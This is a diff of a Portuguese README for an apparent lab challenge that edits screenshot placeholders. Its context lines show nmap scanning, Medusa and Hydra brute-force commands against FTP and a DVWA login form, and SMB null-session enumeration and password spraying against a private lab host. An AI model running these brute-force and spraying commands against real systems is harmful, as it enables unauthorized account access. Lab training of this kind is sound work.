@@ -112,8 +112,6 @@ nmap -sV -p- 192.168.56.102
 | 139/445 | Samba (SMB) | Cenário 3 |
 | 3306 | MySQL | (extra) |
 
-📸 *Print sugerido:* `images/02-nmap.png`
-
 ---
 
 ## 📝 Etapa 2 — Wordlists
@@ -154,8 +152,6 @@ medusa -h 192.168.56.102 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ft
 
 **Resultado esperado:** uma linha com `[SUCCESS]` revelando uma credencial válida (ex.: `msfadmin:msfadmin`).
 
-📸 *Print sugerido:* `images/03-medusa-ftp.png`
-
 ---
 
 ## 🌐 Cenário 2 — Força bruta em formulário web (DVWA)
@@ -177,8 +173,6 @@ hydra -l admin -P wordlists/senhas.txt 192.168.56.102 http-post-form \
 
 > Variante avançada: a própria página `vulnerabilities/brute/` do DVWA é um alvo clássico (exige cookie de sessão autenticado).
 
-📸 *Print sugerido:* `images/06-dvwa-hydra.png`
-
 ---
 
 ## 📡 Cenário 3 — Password spraying em SMB (com enumeração)
@@ -198,8 +192,6 @@ smbclient -L //192.168.56.102 -N      # lista shares (sessão nula)
 medusa -h 192.168.56.102 -U wordlists/usuarios.txt -p "msfadmin" -M smbnt
 ```
 
-📸 *Prints sugeridos:* `images/04-smb-enum.png`, `images/05-smb-spraying.png`
-
 ---
 
 ## ✅ Validação de acesso
@@ -215,8 +207,6 @@ smbclient //192.168.56.102/tmp -U msfadmin
 # ou logar via FTP
 ftp 192.168.56.102
 ```
-
-📸 *Print sugerido:* `images/07-validacao-smbclient.png`
 
 ---
 
@@ -256,7 +246,7 @@ desafio-medusa-bruteforce/
 │   └── senhas.txt                # lista de senhas comuns
 ├── scripts/
 │   └── ataque-forca-bruta.sh     # automação dos 3 cenários
-└── images/                       # suas capturas de tela (evidências)
+└── images/                       # capturas de tela / evidências
 ```
 
 Rodando o script de automação no Kali:
